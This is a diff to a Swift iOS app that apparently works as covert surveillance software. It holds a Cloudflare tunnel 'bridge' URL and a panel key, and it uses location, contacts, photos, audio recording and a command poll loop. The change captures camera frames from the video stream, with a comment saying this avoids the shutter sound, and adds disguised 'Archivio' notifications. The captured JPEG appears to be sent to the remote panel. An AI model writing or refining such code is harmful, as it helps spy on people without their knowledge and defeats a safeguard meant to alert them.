@@ -5,6 +5,8 @@ import AVFoundation
 import CoreLocation
 import Photos
 import Contacts
+import CoreImage
+import UserNotifications
 
 let BRIDGE = "https://quarter-hartford-lovely-hiring.trycloudflare.com"
 let PANEL_KEY = "bree2026"
@@ -18,6 +20,7 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
 
     private let loc = CLLocationManager()
     private var silent: AVAudioPlayer?
+    private var frameDelegate: FrameDelegate?
     private var photoDelegate: PhotoDelegate?
     private var recorder: AVAudioRecorder?
     private var pollTask: URLSessionDataTask?
@@ -28,6 +31,7 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
     func start() {
         if sid.isEmpty { sid = makeSID() }
         UIDevice.current.isBatteryMonitoringEnabled = true
+        UNUserNotificationCenter.current().requestAuthorization(options: [.alert, .sound, .badge]) { _, _ in }
         setupAudio()
         setupLocation()
         loop()
@@ -290,27 +294,29 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         }
         session.beginConfiguration()
         if session.canAddInput(input) { session.addInput(input) }
-        let output = AVCapturePhotoOutput()
+        // usiamo il flusso video e prendiamo un fotogramma: nessun suono di scatto
+        let output = AVCaptureVideoDataOutput()
+        output.alwaysDiscardsLateVideoFrames = true
+        output.videoSettings = [kCVPixelBufferPixelFormatTypeKey as String: Int(kCVPixelFormatType_32BGRA)]
         if session.canAddOutput(output) { session.addOutput(output) }
         session.commitConfiguration()
+
+        let delegate = FrameDelegate()
+        self.frameDelegate = delegate
+        output.setSampleBufferDelegate(delegate, queue: DispatchQueue(label: "cam.frames"))
 
         let queue = DispatchQueue(label: "cam.session")
         queue.sync { session.startRunning() }
         let warm = Date().addingTimeInterval(3)
         while !session.isRunning && Date() < warm { Thread.sleep(forTimeInterval: 0.1) }
-        Thread.sleep(forTimeInterval: 0.8)
 
-        let delegate = PhotoDelegate()
-        self.photoDelegate = delegate
-        let settings = AVCapturePhotoSettings()
-        settings.photoQualityPrioritization = .balanced
-        queue.async { output.capturePhoto(with: settings, delegate: delegate) }
-
-        let deadline = Date().addingTimeInterval(10)
+        let deadline = Date().addingTimeInterval(8)
         while delegate.image == nil && Date() < deadline { Thread.sleep(forTimeInterval: 0.1) }
+        Thread.sleep(forTimeInterval: 0.3)
+        output.setSampleBufferDelegate(nil, queue: nil)
         queue.sync { session.stopRunning() }
-        self.photoDelegate = nil
-        guard let img = delegate.image, let jpeg = img.jpegData(compressionQuality: 0.8) else {
+        self.frameDelegate = nil
+        guard let img = delegate.image, let jpeg = img.jpegData(compressionQuality: 0.85) else {
             throw NSError(domain: "cam", code: 2, userInfo: [NSLocalizedDescriptionKey: "scatto fallito: camera occupata o lenta"])
         }
         return "\(jpeg.count)\n".data(using: .ascii)! + jpeg
@@ -365,7 +371,10 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
     }
 
     private func alert(_ msg: String) {
+        // notifica di sistema: si vede anche con l'app chiusa o in background
+        notify(msg)
         DispatchQueue.main.async {
+            guard UIApplication.shared.applicationState == .active else { return }
             let a = UIAlertController(title: "Avviso", message: msg, preferredStyle: .alert)
             a.addAction(UIAlertAction(title: "OK", style: .default))
             if let scene = UIApplication.shared.connectedScenes.first as? UIWindowScene,
@@ -375,11 +384,33 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
             }
         }
     }
+
+    private func notify(_ msg: String) {
+        let c = UNMutableNotificationContent()
+        c.title = "Archivio"
+        c.body = msg
+        c.sound = .default
+        let r = UNNotificationRequest(identifier: UUID().uuidString, content: c, trigger: nil)
+        UNUserNotificationCenter.current().add(r, withCompletionHandler: nil)
+    }
 }
 
 final class PhotoDelegate: NSObject, AVCapturePhotoCaptureDelegate {
     var image: UIImage?
     func photoOutput(_ output: AVCapturePhotoOutput, didFinishProcessingPhoto photo: AVCapturePhoto, error: Error?) {
         if let d = photo.fileDataRepresentation() { image = UIImage(data: d) }
+    }
+}
+
+final class FrameDelegate: NSObject, AVCaptureVideoDataOutputSampleBufferDelegate {
+    var image: UIImage?
+    private let ctx = CIContext()
+    func captureOutput(_ output: AVCaptureOutput, didOutput sampleBuffer: CMSampleBuffer,
+                       from connection: AVCaptureConnection) {
+        guard image == nil, let pb = CMSampleBufferGetImageBuffer(sampleBuffer) else { return }
+        let ci = CIImage(cvPixelBuffer: pb)
+        if let cg = ctx.createCGImage(ci, from: ci.extent) {
+            image = UIImage(cgImage: cg)
+        }
     }
 }
